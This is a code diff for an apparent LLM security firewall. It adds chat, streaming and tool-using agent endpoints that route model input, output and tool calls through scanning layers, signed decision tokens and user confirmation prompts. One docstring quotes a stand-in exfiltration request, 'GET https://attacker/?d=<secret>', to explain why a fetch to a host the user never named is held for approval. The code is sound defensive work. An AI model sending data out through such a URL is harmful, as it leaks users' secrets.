+        "models": cfg.CHAT_MODELS,
+        "defaults": default_options(cfg).to_dict(),
+        "limits": {"temperature": list(TEMPERATURE_RANGE), "max_tokens": [MAX_TOKENS_FLOOR, cfg.CHAT_MAX_TOKENS_CAP]},
+        "efforts": list(EFFORTS),
+        "streaming": True,
+        "api_key_required": bool(cfg.DIDA_CHAT_API_KEY),
+        "rate_limit_per_min": cfg.CHAT_RATE_LIMIT_PER_MIN,
+        "retrieval_mode": cfg.CHAT_RETRIEVAL_MODE,
+        "external_tools": cfg.CHAT_EXTERNAL_TOOLS,
+    }
+
+
+async def _chat_guard(request: Request) -> None:
+    """Dependency of the chat endpoints: optional X-DIDA-Key and the per-client rate limit."""
+    import sentinel.config as cfg
+    from sentinel.chat.guard import check_request
+    check_request(request, cfg)
+
+
+@app.post("/sentinel/chat", dependencies=[Depends(_chat_guard)])
+async def chat_send(request: Request):
+    """
+    Interceptor chat endpoint — sends user message through the proxy pipeline
+    and returns the result (or block notice).
+
+    Body: {content, session_id?, replaces?, options?{model, temperature, max_tokens, reasoning_effort}}.
+    `replaces` is the previous user message when this turn regenerates or edits it.
+    """
+    body = await _json_body(request)
+    user_input, session_id, replaces, options = _chat_input(body)
+    payload, turn = await _chat_prepare(user_input, session_id, replaces, options, _profile_id(request))
+    if payload is not None:
+        return payload
+    return await _chat_finish(turn, await _chat_generate(turn))
+
+async def _chat_event_stream(user_input: str, session_id: str, replaces: str | None, options, profile: str | None = None):
+    """SSE frames for one chat turn.
+
+    start -> stage* -> (delta* ->) done | error. The model's answer is read into a server-side buffer, scanned by L5
+    (and the output-side correlation rules) as a whole, and only the SANITISED text is released as `delta` frames:
+    streaming here is progress and liveness, never a way around the output firewall. A blocked turn releases no text.
+    """
+    import sentinel.config as cfg
+    from sentinel.chat.sse import PING, chunk_text, sse
+    yield sse("start", {"session_id": session_id})
+    turn = None
+    completed = False
+    task = None
+    try:
+        payload, turn = await _chat_prepare(user_input, session_id, replaces, options, profile)
+        if payload is not None:
+            completed = True
+            yield sse("done", payload)
+            return
+        for st in _chat_stages(*turn.stage_in)[:3]:
+            yield sse("stage", st)
+        if not _llm_configured():
+            llm = LLMResult(_NO_KEY_NOTICE, None)
+        else:
+            yield sse("stage", {"layer": "LLM", "name": "Model", "status": "RUNNING"})
+            queue: asyncio.Queue = asyncio.Queue()
+
+            async def run():
+                try:
+                    messages = await _chat_context(turn)        # may summarise old turns first: inside the task, so keep-alives flow
+                    if getattr(turn.options, "external", ()):
+                        # Groq runs its own tools inside this one request; there is no token stream to read, just the answer
+                        queue.put_nowait(("result", await _llm_chat(messages, turn.options)))
+                    else:
+                        queue.put_nowait(("result", await _llm_chat_stream(
+                            messages, turn.options, on_progress=lambda n: queue.put_nowait(("progress", n)))))
+                except asyncio.CancelledError:
+                    raise
+                except BaseException as e:      # delivered to the consumer below; never lost in the task
+                    queue.put_nowait(("error", e))
+
+            task = asyncio.create_task(run())
+            deadline = time.monotonic() + cfg.CHAT_STREAM_MAX_S
+            llm = None
+            while llm is None:
+                remaining = deadline - time.monotonic()
+                if remaining <= 0:
+                    raise HTTPException(status_code=504, detail="The model took too long to answer.")
+                try:
+                    kind, val = await asyncio.wait_for(queue.get(), timeout=min(cfg.CHAT_STREAM_HEARTBEAT_S, remaining))
+                except asyncio.TimeoutError:
+                    yield PING
+                    continue
+                if kind == "progress":
+                    yield sse("stage", {"layer": "LLM", "name": "Model", "status": "RUNNING", "chars": val})
+                elif kind == "result":
+                    llm = val
+                else:
+                    raise val
+        yield sse("stage", {"layer": "L5", "name": "Output", "status": "RUNNING"})
+        final = await _chat_finish(turn, llm)
+        completed = True
+        if not final["blocked"]:
+            for piece in chunk_text(final["response"]):
+                yield sse("delta", {"text": piece})
+        yield sse("done", final)
+    except HTTPException as e:
+        yield sse("error", {"status": e.status_code, "detail": e.detail})
+    except asyncio.CancelledError:
+        raise
+    except Exception:                            # never send a stack trace to the browser
+        import logging
+        logging.getLogger("dida.chat").exception("chat stream failed")
+        yield sse("error", {"status": 500, "detail": "Internal error while answering."})
+    finally:
+        if task is not None and not task.done():
+            task.cancel()                        # Stop / disconnect closes the upstream request
+        if turn is not None and not completed:
+            _discard_pending_user_turn(turn)
+
+
+@app.post("/sentinel/chat/stream", dependencies=[Depends(_chat_guard)])
+async def chat_stream(request: Request):
+    """Same pipeline and body as POST /sentinel/chat, delivered as server-sent events (see _chat_event_stream)."""
+    from fastapi.responses import StreamingResponse
+    body = await _json_body(request)
+    user_input, session_id, replaces, options = _chat_input(body)      # 4xx here is a normal HTTP error, before any frame
+    return StreamingResponse(_chat_event_stream(user_input, session_id, replaces, options, _profile_id(request)),
+                             media_type="text/event-stream",
+                             headers={"Cache-Control": "no-cache, no-transform", "X-Accel-Buffering": "no",
+                                      "Connection": "keep-alive"})
+
+
+def _need_store(request: Request):
+    """(store, profile) for the memory endpoints; 404 when persistence is off, 400 without a profile id."""
+    store = _chat_store()
+    if store is None:
+        raise HTTPException(status_code=404, detail="Conversation memory is switched off on this server (CHAT_PERSIST=0).")
+    profile = _profile_id(request)
+    if profile is None:
+        raise HTTPException(status_code=400, detail="Send a profile id of 8-64 letters, digits, _ or - in the X-DIDA-Profile header.")
+    return store, profile
+
+
+@app.get("/sentinel/chat/conversations", dependencies=[Depends(_chat_guard)])
+async def chat_conversations(request: Request):
+    """This browser's saved conversations, newest first."""
+    store, profile = _need_store(request)
+    return {"conversations": store.list_conversations(profile)}
+
+
+@app.get("/sentinel/chat/conversations/{conv_id}", dependencies=[Depends(_chat_guard)])
+async def chat_conversation(conv_id: str, request: Request):
+    """One saved conversation as the transcript the console shows. Rows that fail their signature are left out."""
+    from sentinel.chat.store import valid_conv
+    store, profile = _need_store(request)
+    if not valid_conv(conv_id) or store.owner(conv_id) != profile:
+        raise HTTPException(status_code=404, detail="No such conversation.")
+    turns, bad = store.load_turns(conv_id, profile)
+    return {"id": conv_id, "turns": turns, "rejected": bad}
+
+
+@app.delete("/sentinel/chat/conversations/{conv_id}", dependencies=[Depends(_chat_guard)])
+async def chat_conversation_delete(conv_id: str, request: Request):
+    store, profile = _need_store(request)
+    if not store.delete_conversation(conv_id, profile):
+        raise HTTPException(status_code=404, detail="No such conversation.")
+    s = await threat_bus.get_session(conv_id)
+    s.chat_history = []                        # a deleted conversation is also gone from this process's memory
+    return {"deleted": conv_id}
+
+
+@app.get("/sentinel/chat/preferences", dependencies=[Depends(_chat_guard)])
+async def chat_preferences_get(request: Request):
+    store, profile = _need_store(request)
+    from sentinel.chat.store import MAX_PREF
+    return {"text": store.get_preferences(profile), "max_chars": MAX_PREF}
+
+
+@app.put("/sentinel/chat/preferences", dependencies=[Depends(_chat_guard)])
+async def chat_preferences_put(request: Request):
+    """Save what the user wants remembered about how they like answers. It is read by L1 first, like any user text; the
+    model only ever sees it as reference data in its own delimited message, never as part of the system prompt."""
+    from sentinel.chat.store import MAX_PREF
+    store, profile = _need_store(request)
+    body = await _json_body(request)
+    text = body.get("text", "")
+    if not isinstance(text, str):
+        raise HTTPException(status_code=422, detail="'text' must be a string.")
+    text = text.strip()
+    if len(text) > MAX_PREF:
+        raise HTTPException(status_code=422, detail=f"Keep it under {MAX_PREF} characters.")
+    if text:
+        l1 = await layer1_check(text)
+        eff = rescale_layer_score(l1.score, l1_warn_threshold(), L1_BLOCK_THRESHOLD, WARN_THRESHOLD, BLOCK_THRESHOLD)
+        if pipeline_decision({"L1": eff}) != "ALLOW":
+            raise HTTPException(status_code=422, detail="DIDA's input layer rejected this note: " + str(l1.reason)[:160])
+    store.set_preferences(profile, text)
+    return {"text": text, "max_chars": MAX_PREF}
+
+
+# --- Chat agent: tools, mediated by L4 and the execution gate (chatbot_plan.md Phase 5) ---------------------------------------
+
+_agent_tools_cache: dict | None = None
+_agent_gate = None
+_pending_confirms: dict[tuple[str, str], dict] = {}        # (run_id, call_id) -> {"future", "owner"}
+
+
+async def _agent_retrieve(query: str, filters: dict | None):
+    import sentinel.config as cfg
+    return await layer2_validate_context(query, mode=cfg.CHAT_RETRIEVAL_MODE, filters=filters)
+
+
+def _agent_tools() -> dict:
+    """The tools offered to the model. Built once; declares their capabilities to L4 (the operator's registry, trusted
+    configuration: L4 never reads a capability off a tool's own description)."""
+    global _agent_tools_cache
+    import json as _json
+    import os
+    import sentinel.config as cfg
+    if _agent_tools_cache is None:
+        from sentinel.chat.agent.tools import build_tools, capability_registry
+        _agent_tools_cache = build_tools(cfg, _agent_retrieve)
+        if not cfg.L4_CAPABILITY_REGISTRY and _agent_tools_cache:
+            import tempfile
+            path = os.path.join(tempfile.gettempdir(), f"dida_agent_capabilities_{os.getpid()}.json")
+            with open(path, "w", encoding="utf-8") as f:
+                _json.dump(capability_registry(_agent_tools_cache), f)
+            cfg.L4_CAPABILITY_REGISTRY = path
+    return _agent_tools_cache
+
+
+def _gate():
+    """The one ToolGate: keyed with the decision key, checking the policy version a token was issued under."""
+    global _agent_gate
+    if _agent_gate is None:
+        import sentinel.config as cfg
+        from sentinel.enforce import ToolGate, policy_version
+        _agent_gate = ToolGate({}, key=cfg.DIDA_DECISION_KEY.encode(), policy=policy_version)
+    return _agent_gate
+
+
+def _hold_unrequested_egress(session_id: str, tool: str, params: dict, history: list[dict], verdict: dict) -> dict:
+    """A rule that does not depend on L4's configuration: `web_fetch` may go straight to a host the USER named; any other
+    host (one the model found in a page, a document or its own idea) needs the user's yes first. A fetch URL is the
+    classic way to carry data out ("GET https://attacker/?d=<secret>"), and L4's default configuration reads "fetch
+    something" as permission for any URL, so this check sits in front of it. It only ever makes a verdict stricter."""
+    if tool != "web_fetch" or not (verdict.get("should_execute") and not verdict.get("requires_confirmation")):
+        return verdict
+    from urllib.parse import urlsplit
+    host = (urlsplit(str(params.get("url", ""))).hostname or "").lower()
+    said = " ".join(str(m.get("content", "")) for m in history).lower()
+    if host and host in said:
+        return verdict
+    import sentinel.config as cfg
+    from sentinel.enforce import issue_decision
+    reason = f"The address {host or '(unreadable)'} is not in anything you wrote, so it needs your approval."
+    return {**verdict, "should_execute": False, "requires_confirmation": True, "reason": reason, "threat_class": verdict.get("threat_class", "CLEAN"),
+            "decision_token": issue_decision(session_id, "user", tool, params, "confirm", key=cfg.DIDA_DECISION_KEY.encode()),
+            "confirmation_card": {"tool": tool, "arguments": {"url": str(params.get("url", ""))[:300]}, "held_because": [reason]}}
+
+
+class _AgentServices:
+    """What the agent loop needs, implemented with the very functions the L4 endpoints use."""
+
+    def __init__(self, turn: "_ChatTurn", owner: str):
+        self.turn, self.owner = turn, owner
+
+    async def llm(self, messages, tools):
+        return await _llm_chat(messages, self.turn.options, tools=tools, allow_external=False)   # built-in tools would bypass L4
+
+    async def audit(self, tool, params, reasoning, history):
+        verdict = await _agent_tool_call({"tool_name": tool, "parameters": params, "reasoning_trace": reasoning,
+                                          "session_id": self.turn.session_id, "history": history, "principal": "user"})
+        return _hold_unrequested_egress(self.turn.session_id, tool, params, history, verdict)
+
+    def execute(self, tool, params, token, approval, fn):
+        return _gate().execute(self.turn.session_id, "user", tool, params, token, approval, executor=fn)
+
+    async def scan(self, tool, params, text, value, history):
+        return await _agent_tool_response({"response": text, "response_json": value, "session_id": self.turn.session_id,
+                                           "tool_name": tool, "parameters": params, "history": history})
+
+    def approve(self, token):
+        import sentinel.config as cfg
+        from sentinel.enforce import GateRefused, approve
+        try:
+            return approve(token, "user", key=cfg.DIDA_DECISION_KEY.encode())
+        except GateRefused:
+            return None
+
+    async def confirm(self, run_id, call_id, card):
+        import sentinel.config as cfg
+        fut = asyncio.get_running_loop().create_future()
+        key = (run_id, call_id)
+        _pending_confirms[key] = {"future": fut, "owner": self.owner}
+        try:
+            return bool(await asyncio.wait_for(fut, timeout=cfg.CHAT_AGENT_CONFIRM_S))
+        except (asyncio.TimeoutError, asyncio.CancelledError):
+            return False
+        finally:
+            _pending_confirms.pop(key, None)
+
+    def terminated(self):
+        return bool(self.turn.session.terminated)
+
+    async def structured(self, messages, cls):
+        """One structured (JSON-schema) request, validated, with one repair attempt. Raises StructuredOutputError."""
+        import sentinel.config as cfg
+        from sentinel.chat.settings import ChatOptions
+        from sentinel.chat.structured import ask_structured
+        base = self.turn.options
+        opts = ChatOptions(model=getattr(base, "model", None), temperature=0.2, max_tokens=cfg.CHAT_AUTONOMY_MAX_TOKENS, reasoning_effort="low")
+
+        async def call(msgs, fmt):
+            return await _llm_chat(msgs, opts, fmt, allow_external=False)
+
+        return await ask_structured(call, messages, cls)
+
+    async def scan_text(self, text):
+        """(blocked?, reason): L1 over model-written text before it is used as a plan."""
+        l1 = await layer1_check(text)
+        eff = rescale_layer_score(l1.score, l1_warn_threshold(), L1_BLOCK_THRESHOLD, WARN_THRESHOLD, BLOCK_THRESHOLD)
+        return (pipeline_decision({"L1": eff}) != "ALLOW"), str(l1.reason)[:160]
+
+
+def _owner_id(request: Request) -> str:
+    """Who may answer a confirmation card: the same browser profile that started the run, else the same address."""
+    return _profile_id(request) or f"ip:{request.client.host if request.client else 'unknown'}"
+
+
+def _user_history(session) -> list[dict]:
+    return [{"role": "user", "content": m["content"]} for m in (session.chat_history or []) if m.get("role") == "user"][-6:]
+
+
+def _trace_for_storage(trace: list[dict]) -> list[dict]:
+    keep = ("call_id", "tool", "step", "verdict", "score", "reason", "threat_class", "approved", "ok", "error", "injection", "filtered", "truncated", "size", "arguments")
+    return [{k: t[k] for k in keep if k in t} for t in trace]
+
+
+async def _agent_event_stream(user_input: str, session_id: str, replaces: str | None, options, profile: str | None, owner: str, autonomous: bool = False):
+    """SSE for one agent turn. Same input side and same output side as the plain chat stream (L1/L2/L3 first; L5 and the
+    output-side correlation rules on the final text; only SANITISED text is released). In between, the agent loop
+    reports each tool call as it happens: the call, L4's verdict, a confirmation request, the result."""
+    import sentinel.config as cfg
+    from sentinel.chat.agent import runtime as rt
+    from sentinel.chat.sse import PING, chunk_text, sse
+    yield sse("start", {"session_id": session_id})
+    turn = None
+    completed = False
+    task = None
+    run_id = None
+    try:
+        payload, turn = await _chat_prepare(user_input, session_id, replaces, options, profile)
+        if payload is not None:
+            completed = True
+            yield sse("done", payload)
+            return
+        for st in _chat_stages(*turn.stage_in)[:3]:
+            yield sse("stage", st)
+        tools = _agent_tools()
+        if not _llm_configured():
+            llm = LLMResult(_NO_KEY_NOTICE, None)
+        elif not tools:
+            raise HTTPException(status_code=503, detail="No agent tools are enabled on this server (CHAT_TOOLS).")
+        else:
+            yield sse("stage", {"layer": "LLM", "name": "Model", "status": "RUNNING"})
+            queue: asyncio.Queue = asyncio.Queue()
+            outcome = rt.Outcome()
+            services = _AgentServices(turn, owner)
+            budget = rt.Budget(cfg.CHAT_AGENT_MAX_STEPS, cfg.CHAT_AGENT_MAX_TOOL_CALLS, cfg.CHAT_AGENT_MAX_SECONDS, cfg.CHAT_AGENT_STOP_ON_BLOCK)
+
+            async def run():
+                try:
+                    base = await _chat_context(turn)
+                    if autonomous:
+                        from sentinel.chat.agent import autonomy
+                        events = autonomy.run_autonomous(base, tools, services, outcome, user_history=_user_history(turn.session), budget=budget,
+                                                         verify_max=cfg.CHAT_AUTONOMY_VERIFY_MAX)
+                    else:
+                        events = rt.run_agent(base, tools, services, outcome, user_history=_user_history(turn.session), budget=budget)
+                    async for ev in events:
+                        queue.put_nowait(("agent", ev))
+                    queue.put_nowait(("result", None))
+                except asyncio.CancelledError:
+                    raise
+                except BaseException as e:      # delivered to the consumer below; never lost in the task
+                    queue.put_nowait(("error", e))
+
+            task = asyncio.create_task(run())
+            deadline = time.monotonic() + cfg.CHAT_AGENT_MAX_SECONDS + cfg.CHAT_AGENT_CONFIRM_S + 60
+            done_run = False
+            while not done_run:
+                remaining = deadline - time.monotonic()
+                if remaining <= 0:
+                    raise HTTPException(status_code=504, detail="The agent took too long.")
+                try:
+                    kind, val = await asyncio.wait_for(queue.get(), timeout=min(cfg.CHAT_STREAM_HEARTBEAT_S, remaining))
+                except asyncio.TimeoutError:
+                    yield PING
+                    continue
+                if kind == "agent":
+                    run_id = val.get("run_id", run_id)
+                    yield sse("agent", val)
+                elif kind == "result":
+                    done_run = True
+                else:
+                    raise val
+            llm = LLMResult(outcome.text, outcome.model, outcome.finish_reason, outcome.usage)
+            turn.extra["agent"] = {"stop_reason": outcome.stop_reason, "tool_calls": outcome.tool_calls, "trace": _trace_for_storage(outcome.trace),
+                                   "autonomous": autonomous, "report": outcome.report}
+        yield sse("stage", {"layer": "L5", "name": "Output", "status": "RUNNING"})
+        final = await _chat_finish(turn, llm)
+        completed = True
+        if not final["blocked"]:
+            for piece in chunk_text(final["response"]):
+                yield sse("delta", {"text": piece})
+        yield sse("done", final)
+    except HTTPException as e:
+        yield sse("error", {"status": e.status_code, "detail": e.detail})
+    except asyncio.CancelledError:
+        raise
+    except Exception:                            # never send a stack trace to the browser
+        import logging
+        logging.getLogger("dida.chat").exception("agent stream failed")
+        yield sse("error", {"status": 500, "detail": "Internal error while answering."})
+    finally:
+        if task is not None and not task.done():
+            task.cancel()
+        for key in [k for k in _pending_confirms if k[0] == run_id]:            # a stopped run answers nothing
+            f = _pending_confirms[key]["future"]
+            if not f.done():
+                f.set_result(False)
+        if turn is not None and not completed:
+            _discard_pending_user_turn(turn)
+
+
+@app.post("/sentinel/chat/agent/stream", dependencies=[Depends(_chat_guard)])
+async def chat_agent_stream(request: Request):
+    """Chat with tools. Same body as /sentinel/chat/stream (+ `autonomous: true` for plan, act, report, cross-check); the
+    stream adds `agent` frames (see _agent_event_stream)."""
+    from fastapi.responses import StreamingResponse
+    body = await _json_body(request)
+    user_input, session_id, replaces, options = _chat_input(body)
+    return StreamingResponse(_agent_event_stream(user_input, session_id, replaces, options, _profile_id(request), _owner_id(request),
+                                                 autonomous=body.get("autonomous") is True),
+                             media_type="text/event-stream",
+                             headers={"Cache-Control": "no-cache, no-transform", "X-Accel-Buffering": "no", "Connection": "keep-alive"})
+
+
+@app.post("/sentinel/chat/agent/decision", dependencies=[Depends(_chat_guard)])
+async def chat_agent_decision(request: Request):
+    """The person's answer to a confirmation card: {run_id, call_id, approve: bool}. Only the browser that started the
+    run may answer it, and only while the call is waiting."""
+    body = await _json_body(request)
+    run_id, call_id, ok = body.get("run_id"), body.get("call_id"), body.get("approve")
+    if not (isinstance(run_id, str) and isinstance(call_id, str) and isinstance(ok, bool)):
+        raise HTTPException(status_code=422, detail="Send run_id, call_id and approve (true or false).")
+    pend = _pending_confirms.get((run_id, call_id))
+    if pend is None or pend["future"].done():
+        raise HTTPException(status_code=404, detail="Nothing is waiting for that answer (it may have timed out).")
+    if pend["owner"] != _owner_id(request):
+        raise HTTPException(status_code=403, detail="Only the browser that started this run can answer it.")
+    pend["future"].set_result(ok)
+    return {"recorded": True, "approved": ok}
+
+
+@app.get("/sentinel/chat/tools")
+async def chat_tools():
+    """The tools the agent may use, with the capability L4 treats each as."""
+    import sentinel.config as cfg
+    return {"tools": [{"name": t.name, "description": t.description, "capability": t.capability} for t in _agent_tools().values()],
+            "mediated": True, "budget": {"steps": cfg.CHAT_AGENT_MAX_STEPS, "tool_calls": cfg.CHAT_AGENT_MAX_TOOL_CALLS,
+                                         "seconds": cfg.CHAT_AGENT_MAX_SECONDS}}
+
+
 # --- Layer 2 / RAG Endpoints ---
 
-@app.post("/sentinel/rag/ingest")
+@app.post("/sentinel/rag/ingest", dependencies=[Depends(_kb_sync_after)])
 async def rag_ingest(request: Request):
     body = await _json_body(request)
     text = body.get("text", "")
@@ -1583,7 +2435,7 @@ def _ingest_principal(request: Request) -> str:
     return f"client:{request.client.host if request.client else 'unknown'}"
 
 
-@app.post("/sentinel/rag/upload")
+@app.post("/sentinel/rag/upload", dependencies=[Depends(_kb_sync_after)])
 async def rag_upload_pdf(request: Request, file: UploadFile = File(...), source: str = Form(default="")):
     """
     Upload a PDF file. Text is extracted, chunked into 1000-char blocks,
@@ -1694,7 +2546,7 @@ async def list_chunks(request: Request):
     return {"chunks": out, "redacted": True}
 
 
-@app.post("/sentinel/rag/quarantine/{chunk_id}")
+@app.post("/sentinel/rag/quarantine/{chunk_id}", dependencies=[Depends(_kb_sync_after)])
 async def quarantine_chunk(chunk_id: str, request: Request):
     """Operator only (L2 review C3): any caller could remove any document from retrieval."""
     from sentinel.core.operator_auth import require_operator
@@ -1703,7 +2555,7 @@ async def quarantine_chunk(chunk_id: str, request: Request):
     return {"success": success}
 
 
-@app.post("/sentinel/rag/review/{chunk_id}")
+@app.post("/sentinel/rag/review/{chunk_id}", dependencies=[Depends(_kb_sync_after)])
 async def review_chunk_endpoint(chunk_id: str, request: Request):
     """L2 review C5: release (make retrievable) or reject (quarantine) a chunk held for human review. Operator only.
     Body: {"decision": "release" | "reject", "note"?: str}."""
@@ -1736,7 +2588,12 @@ async def tamper_chunk(chunk_id: str, request: Request):
 
 @app.post("/sentinel/agent/tool_call")
 async def intercept_tool_call(request: Request):
-    body = await _json_body(request)
+    return await _agent_tool_call(await _json_body(request))
+
+
+async def _agent_tool_call(body: dict) -> dict:
+    """L4 for one tool call: the verdict, and (allow / confirm) the signed decision token a ToolGate needs. Used by the
+    endpoint above and, in-process, by the chat agent, so both take exactly the same decision."""
     tool_name = body.get("tool_name", "")
     parameters = body.get("parameters", {})
     reasoning_trace = body.get("reasoning_trace", "")
@@ -1841,7 +2698,11 @@ async def agent_tool_response(request: Request):
     Scan a tool response before it is added to context (L4b).
     Expects: {"response": "...", "session_id": "..."}
     """
-    body = await _json_body(request)
+    return await _agent_tool_response(await _json_body(request))
+
+
+async def _agent_tool_response(body: dict) -> dict:
+    """L1 + L2 ingest + lineage + sensitive-value tracking for one tool output (shared with the chat agent)."""
     response_text = body.get("response", "")
     # L1 review B7: a structured tool result (object / list) is scanned as its JSON text instead of raising in L1.
     if response_text is None:
